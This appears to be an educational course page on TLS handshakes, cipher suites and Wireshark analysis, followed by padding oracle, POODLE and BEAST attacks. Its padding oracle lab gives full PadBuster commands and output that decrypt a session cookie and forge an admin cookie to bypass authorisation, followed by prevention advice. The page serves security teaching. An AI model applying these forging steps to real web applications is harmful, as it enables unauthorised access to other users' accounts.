+</code></pre></div><p>Lastly, we can decrypt the encrypted file using the corresponding private key:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">openssl pkeyutl -decrypt -inkey rsa.pem -in msg.enc -pkeyopt rsa_padding_mode:oaep -pkeyopt rsa_oaep_md:sha256 &gt; decrypted.txt
+
+cat decrypted.txt
+
+Hello.World
+</code></pre></div></div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>TLS 1.2 Handshake<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>The TLS handshake is the process in which the client and server negotiate all the parameters for the TLS session. It always follows a predefined scheme, except for minor deviations that depend on the specific parameters chosen for the connection.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Cipher Suites</h2>
+<p>In TLS, cipher suites define the cryptographic algorithms used for a connection. That includes the following information:</p>
+<ul>
+<li>The key exchange algorithm</li>
+<li>The method used for authentication</li>
+<li>The encryption algorithm and mode, which provide confidentiality</li>
+<li>The MAC algorithm, which provides integrity protection</li>
+</ul>
+<p>As an example, let's have a look at the following TLS 1.2 cipher suite:
+<code>TLS_DH_RSA_WITH_AES_128_CBC_SHA256</code></p>
+<p>From the name, we can identify the algorithms used by this cipher suite:</p>
+<ul>
+<li>The key exchange algorithm is <code>Diffie-Hellman (DH)</code></li>
+<li>Server authentication is performed via <code>RSA</code></li>
+<li>The encryption algorithm is <code>AES-128</code> in <code>CBC</code> mode</li>
+<li>The MAC algorithm is a <code>SHA256</code> HMAC</li>
+</ul>
+<p>All TLS 1.2 cipher suites follow this naming scheme. The encryption algorithm is symmetric due to its significant performance advantages over asymmetric encryption. The encryption key is exchanged using the key exchange algorithm, a type of asymmetric algorithm. The cipher suite used by a specific connection is negotiated in the handshake.</p>
+<p>Cipher Suites that use the <code>TLS_DHE</code> and <code>TLS_ECDHE</code> key exchange algorithms provide <code>Perfect Forward Secrecy (PFS)</code>, meaning an attacker is unable to decrypt past messages even after obtaining the server's long-term key in the future. In other words, it protects past communication from potential leaks that may occur in the future. Therefore, PFS cipher suites are preferable if the client supports them. If a non-PFS cipher suite is used and an attacker records an encrypted session, they would be able to decrypt it after stealing the server's long-term key.</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Handshake Overview</h2>
+<p>During the handshake, the client and server establish a connection and negotiate all the required parameters to establish a secure channel for application data. The handshake follows a well-defined schema and varies slightly depending on the negotiated cipher suite.</p>
+<p>The handshake begins with the client sending the <code>ClientHello</code> message. This message informs the server that the client wants to establish a secure connection. It contains the latest TLS version supported by the client, as well as a list of cipher suites the client supports.</p>
+<p>The server responds with a <code>ServerHello</code> message. The server chooses a TLS version that is equal to or lower than the version provided by the client. Additionally, the server chooses one of the cipher suites provided in the <code>ClientHello</code>.</p>
+<p>After agreeing on the TLS version and cryptographic parameters, the server provides a certificate in the <code>Certificate</code> message, thereby proving the server's identity to the client.</p>
+<p>If a PFS cipher suite was agreed upon, the server then shares fresh key material in the <code>ServerKeyExchange</code> message. It contains a key share as well as a signature. This is followed by the <code>ServerHelloDone</code> message.</p>
+<p>The client responds with the <code>ClientKeyExchange</code> message, containing the client's key share. After this, the key exchange is concluded, and both parties share a secret that is used to derive a shared symmetric key. Both parties transmit a <code>ChangeCipherSpec</code> message to indicate that all following messages are encrypted using the computed symmetric key. From this point forward, all data is encrypted and MAC-protected.</p>
+<p>The final messages in the TLS 1.2 handshake are the <code>Finished</code> messages. They prove to both participants that the key exchange and authentication process succeeded and ensure the integrity of the handshake. These messages are already encrypted using the established cryptographic channel.</p>
+<p><img class="md-image" src="../../assets/media/29/2901624ed0b49e22.webp" alt="Diagram of a 10-step communication process between client and server, including messages like &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Key Exchange,&quot; and &quot;Change Cipher Spec.&quot;" width="1600" height="2055" loading="lazy" decoding="async" data-full="../../assets/media/29/2901624ed0b49e22.webp" data-caption="Diagram of a 10-step communication process between client and server, including messages like &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Key Exchange,&quot; and &quot;Change Cipher Spec.&quot;"></p>
+<hr>
+<h2 id="section-3-h2-3" class="anchored">Analyzing a TLS 1.2 Handshake in Wireshark</h2>
+<p>Let's examine a TLS 1.2 handshake using <a href="https://www.wireshark.org/" target="_blank" rel="noopener noreferrer">Wireshark</a>, a network protocol analyzer. It can typically be installed from the package manager:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install wireshark
+</code></pre></div><p>We can then start Wireshark with a path to a packet capture (or <code>pcap</code>) file to analyze the packets:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">wireshark /path/to/file.pcap
+</code></pre></div><p>After entering the protocol name <code>tls</code> in the filter bar, we can see the TLS handshake in Wireshark:</p>
+<p><img class="md-image" src="../../assets/media/39/39fe8b4d04691c85.webp" alt="Network packet capture showing TLSv1.2 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Key Exchange,&quot; and &quot;Change Cipher Spec.&quot;" width="1346" height="143" loading="lazy" decoding="async" data-full="../../assets/media/39/39fe8b4d04691c85.webp" data-caption="Network packet capture showing TLSv1.2 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Key Exchange,&quot; and &quot;Change Cipher Spec.&quot;"></p>
+<p>When expanding the <code>ClientHello</code> message, we can inspect the TLS version and supported cipher suites sent by the client:</p>
+<p><img class="md-image" src="../../assets/media/52/528af8d1f4e95e40.webp" alt="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Client Hello.&quot; Includes content type, version, random data, session ID, and cipher suites like TLS_RSA_WITH_AES_128_CBC_SHA." width="1086" height="432" loading="lazy" decoding="async" data-full="../../assets/media/52/528af8d1f4e95e40.webp" data-caption="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Client Hello.&quot; Includes content type, version, random data, session ID, and cipher suites like TLS_RSA_WITH_AES_128_CBC_SHA."></p>
+<p>Doing the same in the <code>ServerHello</code> message reveals the TLS version and cipher suite chosen by the server for this TLS connection:</p>
+<p><img class="md-image" src="../../assets/media/cf/cfbf09d673065987.webp" alt="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Server Hello.&quot; Includes content type, version, random data, session ID, cipher suite TLS_RSA_WITH_3DES_EDE_CBC_SHA, and extensions." width="1081" height="363" loading="lazy" decoding="async" data-full="../../assets/media/cf/cfbf09d673065987.webp" data-caption="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Server Hello.&quot; Includes content type, version, random data, session ID, cipher suite TLS_RSA_WITH_3DES_EDE_CBC_SHA, and extensions."></p>
+<p>Lastly, we can inspect the key information sent by the client in the <code>ClientKeyExchange</code> message. In this case, a <code>TLS_RSA</code> cipher suite was chosen. Therefore, the key information sent by the client is the shared key encrypted with the server's public key.</p>
+<p><img class="md-image" src="../../assets/media/3b/3b143bc600cf0237.webp" alt="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Client Key Exchange.&quot; Includes content type, version, RSA Encrypted PreMaster Secret with encrypted length and value." width="1090" height="275" loading="lazy" decoding="async" data-full="../../assets/media/3b/3b143bc600cf0237.webp" data-caption="Detailed packet capture showing TLSv1.2 handshake protocol &quot;Client Key Exchange.&quot; Includes content type, version, RSA Encrypted PreMaster Secret with encrypted length and value."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> There is no <code>Server Key Exchange</code> message since the cipher suite does not provide PFS.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>TLS 1.3<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>TLS 1.3 introduced several improvements over TLS 1.2, including the removal of support for insecure cryptographic parameters, thereby reducing complexity. Furthermore, improvements to the handshake were made to allow for faster session establishment.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Cipher Suites and Cryptography</h2>
+<p>Several cryptographic improvements have been made in TLS 1.3. These enhancements include removing older, less secure cryptographic techniques and adding newer, more secure ones. TLS 1.3 also includes improved key exchange algorithms. In particular, TLS 1.3 only supports key exchange algorithms that support PFS.</p>
+<p>For instance, a TLS 1.3 cipher suite looks like this: <code>TLS_AES_128_GCM_SHA256</code></p>
+<p>It is significantly shorter than TLS 1.2 cipher suites, as it only specifies the encryption algorithm and mode, as well as the hash function used for key derivation. TLS 1.3 cipher suites do not specify the server authentication method or the key exchange algorithm.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Handshake</h2>
+<p>Several changes were introduced in the TLS 1.3 handshake process. Some messages have been redesigned for efficiency, while others have been eliminated completely to reduce handshake latency and overhead, enabling faster connection establishment.</p>
+<p>Just like in TLS 1.2, the TLS 1.3 handshake begins with the <code>ClientHello</code> message. However, in TLS 1.3, this message includes the client's key share along with the supported cipher suites, eliminating the need for the <code>ClientKeyExchange</code> message later in the handshake. This key share is contained in an extension that is sent with the <code>ClientHello</code> message.</p>
+<p>The server responds with the <code>ServerHello</code> message, which confirms the key agreement protocol and specifies the chosen cipher suite, similar to TLS 1.2. This message also contains the server's key share. A fresh key share is always transmitted here to guarantee PFS. This replaces the need for the <code>ServerKeyExchange</code> message in TLS 1.2, which was required when PFS cipher suites were used. The server's certificate is transmitted just after the <code>ServerHello</code> message and already uses the encrypted channel. After the <code>Certificate</code> message, the server sends <code>CertificateVerify</code>, a signature over the handshake transcript that proves it holds the private key for the certificate it just presented. This message replaces the signature that TLS 1.2 carried in <code>ServerKeyExchange</code>.</p>
+<p>The handshake concludes with the <code>Finished</code> messages.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> All messages after the <code>ServerHello</code> are already encrypted. In addition, the TLS 1.3 handshake is significantly shorter than the TLS 1.2 handshake.</p>
+    </div>
+</div>
+<p><img class="md-image" src="../../assets/media/10/10ec605a0156d0c9.webp" alt="Diagram of a 3-step communication process between client and server. Step 1: Client Hello, supported cipher suites, key agreement protocol, key share. Step 2: Server Hello, key agreement protocol, key share, server finished. Step 3: Client checks certificate, generates keys, client finished." width="1600" height="753" loading="lazy" decoding="async" data-full="../../assets/media/10/10ec605a0156d0c9.webp" data-caption="Diagram of a 3-step communication process between client and server. Step 1: Client Hello, supported cipher suites, key agreement protocol, key share. Step 2: Server Hello, key agreement protocol, key share, server finished. Step 3: Client checks certificate, generates keys, client finished."></p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">Analyzing a TLS 1.3 Handshake in Wireshark</h2>
+<p>When looking at a TLS 1.3 handshake in Wireshark, the differences from a TLS 1.2 handshake become apparent. In particular, we can see that there is no <code>ClientKeyExchange</code> since it has been removed. The server's <code>Certificate</code> message is already encrypted:</p>
+<p><img class="md-image" src="../../assets/media/c4/c44d1fa61df21268.webp" alt="Network packet capture showing TLSv1.3 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Change Cipher Spec,&quot; and &quot;Application Data.&quot;" width="1600" height="117" loading="lazy" decoding="async" data-full="../../assets/media/c4/c44d1fa61df21268.webp" data-caption="Network packet capture showing TLSv1.3 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Change Cipher Spec,&quot; and &quot;Application Data.&quot;"></p>
+<p>We can find the client's key share in the <code>key_share</code> extension in the <code>ClientHello</code> message. In this case, the client selects two different shares for two distinct groups. That is because the group is selected by the server in the <code>ServerHello</code> message, which the client has not yet received. Therefore, the client transmits multiple shares to increase the chance of agreement on a group with the server:</p>
+<p><img class="md-image" src="../../assets/media/17/1767ec9dfedb8ea7.webp" alt="Key share extension details showing type, length, and key share entries. Includes groups x25519 and secp256r1 with key exchange lengths and values." width="982" height="241" loading="lazy" decoding="async" data-full="../../assets/media/17/1767ec9dfedb8ea7.webp" data-caption="Key share extension details showing type, length, and key share entries. Includes groups x25519 and secp256r1 with key exchange lengths and values."></p>
+<p>The server's key share can be inspected in the <code>key_share</code> extension in the <code>ServerHello</code> message. The server chooses a group and only transmits its key share for that group:</p>
+<p><img class="md-image" src="../../assets/media/a5/a55feec789481ddd.webp" alt="Key share extension details showing type, length, and key share entry. Group x25519 with key exchange length 32 and a key exchange value." width="919" height="148" loading="lazy" decoding="async" data-full="../../assets/media/a5/a55feec789481ddd.webp" data-caption="Key share extension details showing type, length, and key share entry. Group x25519 with key exchange length 32 and a key exchange value."></p>
+<p>From this point on, all transmitted data is encrypted, as indicated by the <code>EncryptedApplicationData</code> tag in Wireshark.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Padding Oracles<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Padding Oracle attacks are cryptographic attacks that result from the verbose leakage of information about the decryption process. They are not specific to TLS but can be present in any application that mishandles encryption or decryption.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">What is Padding?</h2>
+<p>To understand Padding Oracle attacks, we first need to examine what padding is and why it is required.</p>
+<p>Block ciphers, a type of symmetric encryption algorithm, operate by splitting the input into <code>blocks</code> and encrypting the input block by block, hence the name. To do so, the input length must be divisible by the block size. Padding is the data added to the input to achieve the correct length. For instance, AES has a block size of 16 bytes, so if we want to encrypt a 30-byte input, we need to add 2 bytes of padding to make it a multiple of the block size.</p>
+<p>When padding is added to the plaintext before encryption, it must be removed from the result of the decryption operation to reconstruct the original plaintext. In particular, the padding needs to be reversible. This sounds intuitive, but might not be trivial. Consider the following example padding:</p>
+<ul>
+<li>We are using a block cipher with a block size of 8 bytes</li>
+<li>Our padding scheme works by appending the byte <code>FF</code> until a multiple of the block size is reached</li>
+</ul>
+<p>Now consider that we want to encrypt the plaintext byte stream <code>DE AD BE EF FF</code>. Since the length of this plaintext is 5 bytes, we need to append 3 bytes of padding such that the plaintext becomes <code>DE AD BE EF FF FF FF FF</code>. Now we can encrypt this plaintext using our block cipher and transmit it to the target. After the target received the encrypted message, they decrypt it, resulting in the same plaintext <code>DE AD BE EF FF FF FF FF</code>. To reverse the padding, all trailing bytes <code>FF</code> are removed, resulting in the plaintext <code>DE AD BE EF</code>. However, compared to the original message, this decryption is incorrect. That is because the trailing byte <code>FF</code> of the original plaintext is identical to the padding byte. Therefore, it is impossible to determine how many padding bytes must be stripped after decryption. Most padding schemes solve this problem by not simply appending a fixed byte to the end of the plaintext, but encoding the length of the padding as well. That way, the target can compute the padding length after decryption and remove the padding bytes accordingly.</p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Padding Oracles</h2>
+<p>Padding Oracle attacks result from the verbose leakage of error messages regarding padding caused by improper implementation or use of cryptographic protocols. As such, padding oracle vulnerabilities are not specific to TLS. Instead, they apply to any situation where padding is mishandled under these circumstances.</p>
+<p>More specifically, a padding oracle attack exploits the fact that information about improper padding of a decrypted ciphertext is verbosely leaked, hence the name <code>padding oracle</code>. Since the applied padding scheme is generally known in advance, an attacker may be able to forge ciphertexts and brute-force the correct padding byte, which can lead to plaintext leakage. This allows an attacker to decrypt ciphertexts without access to the decryption key. In some cases, an attacker might even be able to encrypt his own plaintext without knowledge of the key.</p>
+<p>Decryption in CBC mode works by computing an intermediate result from the current ciphertext block and XORing it with the previous ciphertext block to form the current plaintext block. We assume we are working on the last ciphertext block, so the resulting plaintext contains padding bytes. The attack works by modifying the previous block until a valid padding is reached in the current block, which leaks the intermediate result of the current block. Combining this intermediate result with the knowledge of the unmodified previous block leaks a plaintext byte of the current block. Applying this attack recursively byte-wise leads to the complete decryption of the last plaintext block. The attack can then be applied block-wise to decrypt the complete plaintext without knowledge of the decryption key.</p>
+<p><img class="md-image" src="../../assets/media/00/0096990bfa992be4.webp" alt="Diagram of Cipher Block Chaining (CBC) mode decryption. Shows ciphertext blocks being decrypted with a key, using block cipher decryption, and combined with an Initialization Vector (IV) to produce plaintext." width="1600" height="865" loading="lazy" decoding="async" data-full="../../assets/media/00/0096990bfa992be4.webp" data-caption="Diagram of Cipher Block Chaining (CBC) mode decryption. Shows ciphertext blocks being decrypted with a key, using block cipher decryption, and combined with an Initialization Vector (IV) to produce plaintext."></p>
+<p>We can identify servers vulnerable to padding oracle attacks by observing their behavior when they receive incorrect padding. Any difference in behavior to a correctly padded message can indicate a vulnerability, including verbose error messages, differences in the HTTP status code, variances in the HTTP body, or timing differences.</p>
+<hr>
+<h2 id="section-5-h2-3" class="anchored">Tools</h2>
+<p>Now, let's try to identify and exploit a padding oracle vulnerability in practice. To accomplish this, we will use the tool <a href="https://github.com/AonCyberLabs/PadBuster" target="_blank" rel="noopener noreferrer">PadBuster</a>. It can either be downloaded from the GitHub repository and used with Perl, or installed via the package manager:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install padbuster
+</code></pre></div><h4>Identification</h4>
+<p>When we start the exercise at the end of this section, we can see that we have a basic login page:</p>
+<p><img class="md-image" src="../../assets/media/c0/c0ada363a48c7468.webp" alt="Login page with &quot;Crypto Panel - Coming Soon&quot; message. Fields for username and password, and a login button." width="833" height="154" loading="lazy" decoding="async" data-full="../../assets/media/c0/c0ada363a48c7468.webp" data-caption="Login page with &quot;Crypto Panel - Coming Soon&quot; message. Fields for username and password, and a login button."></p>
+<p>After logging in with the provided credentials and inspecting the traffic in Burp, we can see that the application sets a custom cookie of the form <code>user=AAAAAAAAAAAAAAAAAAAAAJQB/nhNEuPuNC8ox7cN1z0=</code>. The cookie appears to be base64 encoded. However, decoding it reveals only binary data. After attempting to access the admin panel in the application, we get an <code>Unauthorized</code> response:</p>
+<p><img class="md-image" src="../../assets/media/64/64dea4ed8bfcf9c1.webp" alt="HTTP request and response details. Request: GET /admin, host 127.0.0.1, user-agent details, and cookie. Response: HTTP/1.0 401 Unauthorized, content type text/html, server details, and date." width="1600" height="272" loading="lazy" decoding="async" data-full="../../assets/media/64/64dea4ed8bfcf9c1.webp" data-caption="HTTP request and response details. Request: GET /admin, host 127.0.0.1, user-agent details, and cookie. Response: HTTP/1.0 401 Unauthorized, content type text/html, server details, and date."></p>
+<p>If we change the <code>user</code> cookie in the request to <code>/admin</code>, we get a different error message:</p>
+<p><img class="md-image" src="../../assets/media/88/883464df9daa3c24.webp" alt="HTTP request and response details. Request: GET /admin, host 127.0.0.1, user-agent details, and invalid cookie. Response: HTTP/1.0 500 Internal Server Error, content type text/html, server details, and &quot;Invalid Padding&quot; message." width="1600" height="266" loading="lazy" decoding="async" data-full="../../assets/media/88/883464df9daa3c24.webp" data-caption="HTTP request and response details. Request: GET /admin, host 127.0.0.1, user-agent details, and invalid cookie. Response: HTTP/1.0 500 Internal Server Error, content type text/html, server details, and &quot;Invalid Padding&quot; message."></p>
+<p>This error message reveals information about the padding in the ciphertext that is contained in the cookie. Therefore, the web server might be vulnerable to a padding oracle attack.</p>
+<h4>Exploitation</h4>
+<p>To verify that the server is vulnerable, we will use PadBuster. To display the help, we can type <code>padbuster</code> into a terminal:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">padbuster
+
++-------------------------------------------+
+| PadBuster - v0.3.3                        |
+| Brian Holyfield - Gotham Digital Science  |
+| labs@gdssecurity.com                      |
++-------------------------------------------+
+    
+    Use: padbuster URL EncryptedSample BlockSize [options]
+
+&lt;SNIP&gt;
+</code></pre></div><p>PadBuster needs the URL, an encrypted sample, and the block size. We obtained an encrypted sample in the <code>user</code> cookie, and we can specify the URL to the admin endpoint. We do not know the block size, but we can guess it. We will start with a block size of 16, as this is the standard block size for AES. In practice, we may need to try different block sizes if the attack fails. Typical block sizes are 8 and 16.</p>
+<p>Additionally, we need to specify that the ciphertext is contained within a cookie, which we can do with the <code>-cookies</code> flag. If the payload was transmitted in a POST parameter, we would have to use the <code>-post</code> parameter.</p>
+<p>We can also specify the data encoding with the <code>-encoding</code> flag. In this case, the data is base64 encoded, which corresponds to the value <code>0</code>. This results in the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">padbuster http://&lt;IP&gt;:&lt;PORT&gt;/admin "AAAAAAAAAAAAAAAAAAAAAJQB/nhNEuPuNC8ox7cN1z0=" 16 -encoding 0 -cookies "user=AAAAAAAAAAAAAAAAAAAAAJQB/nhNEuPuNC8ox7cN1z0="
+
+&lt;SNIP&gt;
+
+The following response signatures were returned:
+
+-------------------------------------------------------
+<span class="hljs-meta prompt_">ID# </span><span class="language-bash">Freq    Status  Length  Location</span>
+-------------------------------------------------------
+1   2   401 12  N/A
+2 **    254 500 15  N/A
+-------------------------------------------------------
+
+Enter an ID that matches the error condition
+NOTE: The ID# marked with ** is recommended : 2
+
+Continuing test with selection 2
+
+[+] Success: (253/256) [Byte 16]
+[+] Success: (256/256) [Byte 15]
+[+] Success: (137/256) [Byte 14]
+[+] Success: (150/256) [Byte 13]
+[+] Success: (159/256) [Byte 12]
+[+] Success: (142/256) [Byte 11]
+[+] Success: (140/256) [Byte 10]
+[+] Success: (219/256) [Byte 9]
+[+] Success: (149/256) [Byte 8]
+[+] Success: (130/256) [Byte 7]
+[+] Success: (157/256) [Byte 6]
+[+] Success: (207/256) [Byte 5]
+[+] Success: (129/256) [Byte 4]
+[+] Success: (149/256) [Byte 3]
+[+] Success: (132/256) [Byte 2]
+[+] Success: (155/256) [Byte 1]
+
+Block 1 Results:
+[+] Cipher Text (HEX): 9401fe784d12e3ee342f28c7b70dd73d
+[+] Intermediate Bytes (HEX): 757365723d6874622d7374646e740202
+[+] Plain Text: user=htb-stdnt
+
+Use of uninitialized value $plainTextBytes in concatenation (.) or string at /usr/bin/padbuster line 361, &lt;STDIN&gt; line 1.
+-------------------------------------------------------
+** Finished ***
+
+[+] Decrypted value (ASCII): user=htb-stdnt
+
+[+] Decrypted value (HEX): 757365723D6874622D7374646E740202
+
+[+] Decrypted value (Base64): dXNlcj1odGItc3RkbnQCAg==
+
+-------------------------------------------------------
+</code></pre></div><p>PadBuster looks for differences in the response to determine whether the padding was valid and asks us to confirm the choice. In this case, we can use the suggested value of 2. PadBuster is also able to look at the content of the response when the <code>-usebody</code> flag is specified. By default, it only looks at the response status code and length.
+After doing so, PadBuster successfully executes a padding oracle attack and decrypts the cookie value: <code>user=htb-stdnt</code>.</p>
+<p>We could also tell PadBuster to look for a specific error string to determine whether the padding was valid. To do so, we can use the <code>-error</code> flag and provide the error string. In our web application, that would be <code>-error 'Invalid Padding'</code>.</p>
+<h4>Encrypting Custom Value</h4>
+<p>By decrypting the cookie, we can deduce that it stores the logged-in user's username. To access the admin panel, we can attempt to encrypt our own forged cookie for another user, for instance, the <code>admin</code> user. To do so, we can use PadBuster's <code>-plaintext</code> flag and specify the plaintext we want to encrypt:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">padbuster http://&lt;IP&gt;:&lt;PORT&gt;/admin "AAAAAAAAAAAAAAAAAAAAAJQB/nhNEuPuNC8ox7cN1z0=" 16 -encoding 0 -cookies "user=AAAAAAAAAAAAAAAAAAAAAJQB/nhNEuPuNC8ox7cN1z0=" -plaintext "user=admin" 
+
+&lt;SNIP&gt;
+
+The following response signatures were returned:
+
+-------------------------------------------------------
+<span class="hljs-meta prompt_">ID# </span><span class="language-bash">Freq    Status  Length  Location</span>
+-------------------------------------------------------
+1   1   401 12  N/A
+2 **    255 500 15  N/A
+-------------------------------------------------------
+
+Enter an ID that matches the error condition
+NOTE: The ID# marked with ** is recommended : 2
+
+Continuing test with selection 2
+
+[+] Success: (97/256) [Byte 16]
+[+] Success: (9/256) [Byte 15]
+[+] Success: (179/256) [Byte 14]
+[+] Success: (174/256) [Byte 13]
+[+] Success: (215/256) [Byte 12]
+[+] Success: (235/256) [Byte 11]
+[+] Success: (61/256) [Byte 10]
+[+] Success: (249/256) [Byte 9]
+[+] Success: (221/256) [Byte 8]
+[+] Success: (192/256) [Byte 7]
+[+] Success: (197/256) [Byte 6]
+[+] Success: (207/256) [Byte 5]
+[+] Success: (96/256) [Byte 4]
+[+] Success: (233/256) [Byte 3]
+[+] Success: (85/256) [Byte 2]
+[+] Success: (192/256) [Byte 1]
+
+Block 1 Results:
+[+] New Cipher Text (HEX): 25d77cdf00512e4766aa152a5048f398
+[+] Intermediate Bytes (HEX): 50a419ad3d304a2a0fc4132c564ef59e
+
+-------------------------------------------------------
+** Finished ***
+
+[+] Encrypted value is: Jdd83wBRLkdmqhUqUEjzmAAAAAAAAAAAAAAAAAAAAAA%3D
+-------------------------------------------------------
+</code></pre></div><p>Setting the encrypted value as the user cookie allows us to access the admin panel in the web application.</p>
+<p>Alternatively to PadBuster, there is an extension for Burp called <a href="https://github.com/portswigger/padding-oracle-hunter" target="_blank" rel="noopener noreferrer">Padding Oracle Hunter</a> that we can use to identify and exploit padding oracle vulnerabilities.</p>
+<hr>
+<h2 id="section-5-h2-4" class="anchored">Prevention</h2>
+<p>Generally, authenticating  the ciphertext before decrypting it by using <code>Authenticated Encryption with Associated Data (AEAD)</code> ensures a tampered ciphertext is rejected before any padding is parsed. As such, using AEAD prevents CBC record-layer padding oracle attacks entirely. AEAD modes include <code>AES-GCM</code> and <code>ChaCha20-Poly1305</code>.</p>
+<p>Padding Oracle attacks arise from improper use of cryptographic algorithms. Even if the encryption algorithm is secure, it may still be vulnerable if misused. In particular, padding oracle attacks can be prevented by not disclosing to the user that the padding was invalid. Instead of displaying a specific error message about invalid padding, a generic error message should be displayed when the decryption fails. The application must behave the same way regardless of whether the expected padding is correct. Most importantly, remember that you should "<a href="https://www.infosecinstitute.com/resources/cryptography/the-dangers-of-rolling-your-own-encryption/" target="_blank" rel="noopener noreferrer">Never Roll-Your-Own Crypto</a>", and instead rely on standard encryption libraries.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>POODLE &amp; BEAST<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Some attacks specifically target weaknesses in the use of CBC mode in older TLS versions. These attacks include <a href="https://www.openssl.org/~bodo/ssl-poodle.pdf" target="_blank" rel="noopener noreferrer">Padding Oracle On Downgraded Legacy Encryption (POODLE)</a> and <a href="https://bug665814.bmoattachments.org/attachment.cgi?id=540839" target="_blank" rel="noopener noreferrer">Browser Exploit Against SSL/TLS (BEAST)</a>.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">POODLE Attack</h2>
+<p><code>POODLE</code> is a padding oracle attack that targets encrypted data transmitted in SSL 3.0. Successfully exploiting it enables an attacker to decrypt network traffic and compromise confidential data, such as credentials. However, to do so, an attacker must intercept ciphertexts and be able to communicate with the target server.</p>
+<p>The padding scheme used in SSL 3.0 is as follows:</p>
+<ul>
+<li>the last byte is the length of the padding (excluding the length itself)</li>
+<li>all padding bytes can have an arbitrary value</li>
+</ul>
+<p>As an example, let's assume we are using an 8-byte block length and our plaintext is the 4 bytes <code>DE AD BE EF</code>. That means we require 4 bytes of padding. The last byte is the length of the padding, excluding the length itself, so it must be <code>03</code>. The remaining padding bytes can be arbitrary, so the byte stream <code>DE AD BE EF 00 00 00 03</code> is correctly padded.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> The length has to be at least <code>00</code>, so if the plaintext size is already a multiple of the block length, we have to append a full block of padding. </p>
+    </div>
+</div>
+<p>The POODLE attack was discovered in 2014 and completely broke SSL 3.0. To exploit it, an attacker forces the victim to send a specially crafted request containing a full block of padding. This means the attacker already knows the last byte of the padding block, since it is the padding size. The attacker intercepts the ciphertext and changes the data in the last block. If this results in a different padding size, the web server interprets the data differently, leading to a MAC error, since SSL 3.0 uses a MAC to provide integrity protection. However, if the padding size remains correct and the web server computes the MAC correctly, no MAC error is thrown. Just like in a textbook padding oracle attack, this leaks an intermediary result of the <code>CBC</code> mode to the attacker, enabling him to compute a byte of the plaintext. Applying this attack recursively allows for the decryption of entire ciphertext blocks.</p>
+<p>This vulnerability results from the fact that padding bytes can be arbitrary except for the length field, and from the web server's different behavior for an incorrect padding length. In particular, the web server throws a MAC error if the MAC is incorrect due to an incorrect padding length.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">BEAST Attack</h2>
+<p>The <code>BEAST</code> attack discovered in 2011 targets predictable IVs in TLS 1.0. The attacker intercepts a correctly encrypted ciphertext and then sends a crafted ciphertext to the target server, allowing the attacker to deduce information about a plaintext block. However, depending on the block size, a block might be sufficiently large to make a brute-force attack on a whole block infeasible. Thus, BEAST additionally relies on a technique that slightly changes the original plaintext by injecting additional characters, ensuring that only one byte in the resulting plaintext block remains unknown. This allows the attacker to brute-force the plaintext byte by byte.</p>
+<p>However, practically exploiting BEAST is rather difficult. That is because BEAST needs to bypass the same-origin policy implemented by modern web browsers to work properly. It therefore requires a separate attack, a same-origin policy bypass, for practical exploitation, limiting the risk of a real-world attack.</p>
+<hr>
+<h2 id="section-6-h2-3" class="anchored">Tools &amp; Prevention</h2>
